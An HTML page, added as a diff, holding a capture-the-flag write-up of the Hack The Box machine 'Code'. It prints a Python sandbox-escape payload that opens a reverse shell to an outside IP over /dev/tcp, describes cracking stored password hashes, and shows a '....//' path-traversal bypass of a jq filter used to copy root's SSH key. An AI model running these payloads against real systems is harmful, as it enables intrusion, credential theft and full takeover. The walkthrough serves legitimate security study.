@@ -1,0 +1,133 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Code - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Code, an easy Hack The Box machine: escaping a keyword-filtered Python sandbox and abusing a single-pass path filter in a backup script.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Code</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-03-26">March 26, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>8 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">Python Sandbox Escape</span>
+                <span class="writeup-tag">Source Review</span>
+                <span class="writeup-tag">jq Bypass</span>
+                <span class="writeup-tag">Path Traversal</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/code/code.png" alt="Code" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconnaissance</h2>
+<p>Code exposes SSH and a single web port, <code>5000</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/01.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-03-26 10:13 EDT" width="974" height="413" loading="lazy" decoding="async"></figure>
+<p>Fingerprinting the web service shows gunicorn serving a "Python Code Editor":</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/02.png" alt="http://10.10.11.62:5000 200 0K CountryRESERVEDZZ, HTMLS, HTTPServergunicorn/20.0.4" width="1602" height="94" loading="lazy" decoding="async"></figure>
+<p>The app is exactly what it says: a small online editor that runs the code you paste and returns whatever it prints. That is our first attack surface, because running arbitrary Python in a sandbox is one bad filter away from running arbitrary commands.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/03.png" alt="3Parrot 05 JHack The Box JOSINT Services (JVuln DB J Privacy and Security JLearning" width="1084" height="178" loading="lazy" decoding="async"></figure>
+
+<h2 id="sandbox">Breaking out of the sandbox</h2>
+<p>Reading the handler that processes <code>/run_code</code> explains the rules. It does not really sandbox the interpreter; it just rejects a blocklist of keywords (<code>eval</code>, <code>exec</code>, <code>import</code>, <code>open</code>, <code>os</code>, <code>system</code>, <code>subprocess</code>, <code>__builtins__</code>...):</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/04.png" alt="redirected_output = sys.stdout = i0.StringIO()" width="1423" height="367" loading="lazy" decoding="async"></figure>
+<p>So we do not need a full Python escape, only a way to spell those words without typing them literally. The classic subclasses trick works: walk from a builtin object to its base, list the subclasses, pick a known one (<code>Quitter</code>), and reach <code>__globals__</code> to get <code>sys.modules</code> and <code>os</code>. Concatenating the strings (<code>'sy'+'s'</code>, <code>'o'+'s'</code>) sidesteps the filter entirely:</p>
+<pre data-language="python"><code>[w for w in 1..__class__.__base__.__subclasses__() if w.__name__=='Quitter'][0].__init__.__globals__['sy'+'s'].modules['o'+'s'].__dict__['sy'+'stem']('bash -c "bash -i &gt;&amp; /dev/tcp/10.10.14.173/445 0&gt;&amp;1"')</code></pre>
+<p>It goes through, and we get a shell. The filter was only matching the words, not the behaviour.</p>
+
+<h2 id="pivot">From app-production to martin</h2>
+<p>We land as the service account and start reading the local data. The app keeps a SQLite database, and the <code>code</code> table stores every snippet users have saved - including their password hashes:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/05.png" alt="app-production@code:~/app/instance$ cat database.db" width="982" height="393" loading="lazy" decoding="async"></figure>
+<p>Those two hashes crack quickly against an offline lookup, and one of them is <code>martin</code>'s password:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/06.png" alt="Supports: LM, NTLM, md2, md4, mds, mds(mds_hex), mds-half, sha1, sha224, sha256, sha384, s" width="1100" height="402" loading="lazy" decoding="async"></figure>
+<p>We switch to that user with <code>su</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/07.png" alt="martin@code: /home/app-production/app/instance$" width="511" height="100" loading="lazy" decoding="async"></figure>
+<p>More importantly, martin has a sudo rule: he can run <code>/usr/bin/backy.sh</code> as root without a password. That is the whole escalation:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/08.png" alt="secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin" width="951" height="198" loading="lazy" decoding="async"></figure>
+<p>And his password, as you would expect by now, is sitting in rockyou:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/09.png" alt="grep -n nafeelswordsmaster” /usr/share/wordlists/rockyou.txt" width="689" height="118" loading="lazy" decoding="async"></figure>
+<p>His home folder already contains the backup output from previous runs:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/10.png" alt="backups code_home_app-production_app_2025_March.tar.bz2 code_home_app-production_user.txt_" width="1566" height="481" loading="lazy" decoding="async"></figure>
+
+<h2 id="backy">The backy.sh path traversal</h2>
+<p>We read the script. It takes a JSON task file and archives the directories listed in <code>directories_to_archive</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/11.png" alt="fial LigLott.ry Lat JUst/7DLI/DdiRy . st" width="1073" height="854" loading="lazy" decoding="async"></figure>
+<p>The default task file shows the expected structure:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/12.png" alt="code_home_app-production_app_2024_August.tar.bz2 task.json" width="637" height="368" loading="lazy" decoding="async"></figure>
+<p>Before archiving, the script tries to sanitize the paths with a <code>jq</code> filter that removes every <code>../</code>:</p>
+<pre data-language="bash"><code>updated_json=$(/usr/bin/jq '.directories_to_archive |= map(gsub("\\.\\./"; ""))' "$json_file")</code></pre>
+<p>That is a single-pass string replacement, and single-pass filters are always bypassable. If we write <code>....//</code>, the <code>gsub</code> deletes the <code>../</code> that sits inside it, and what is left is a brand new <code>../</code>. So the sanitization recreates the traversal it was trying to remove.</p>
+<p>We craft the task with <code>/var/....//....//....//root</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/13.png" alt="“Nvar/....// .../l -.../..../root" width="470" height="270" loading="lazy" decoding="async"></figure>
+<p>Running it as root, backy prints the path it is archiving, and the log shows the traversal surviving the filter: <code>/var/../../../../root</code>.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/14.png" alt="2025/03/26 16:51:37 &amp; Archiving: /var/../../../../root" width="1340" height="283" loading="lazy" decoding="async"></figure>
+<p>The same trick works against <code>/home</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/15.png" alt="destination: /home/martin/backups/,%" width="455" height="191" loading="lazy" decoding="async"></figure>
+<p>Either way we end up with a root-owned archive inside martin's folder:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/16.png" alt="-rw-r--r-- 1 martin martin 5879 Mar 26 18:00 code_home_app-production_app_2024_August.tar." width="1041" height="173" loading="lazy" decoding="async"></figure>
+<p>We list its contents: it is <code>/root</code> itself:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/17.png" alt="root/.local/share/nano/" width="743" height="542" loading="lazy" decoding="async"></figure>
+<p>And inside is root's SSH key, because root has an <code>authorized_keys</code> and an <code>id_rsa</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/code/18.png" alt="root root 563 B Mon Aug 26 22:25:57 2024 f authorized_keys" width="795" height="891" loading="lazy" decoding="async"></figure>
+<p>Copy the key out, fix its permissions, and <code>ssh -i id_rsa root@code</code> lands us as root.</p>
+
+<h2 id="why">Why the bypass works</h2>
+<p>The Python escape abuses introspection: from any object we can reach <code>__class__</code>, then <code>__base__</code>, then <code>__subclasses__()</code>, and from a subclass loaded in memory we get <code>__init__.__globals__</code> - the module namespace where <code>sys</code> and <code>os</code> already live. The blocklist never sees those names because we build them at runtime.</p>
+<p>The shell escape abuses the same idea on the filesystem. <code>gsub</code> is not recursive and does not re-scan its own output, so nesting the pattern inside itself leaves a valid <code>../</code> behind. Whenever a defense is "remove the dangerous substring once", the answer is to make removing it produce the dangerous substring again.</p>
+
+        </div>
+  </article>
+</body>
+</html>
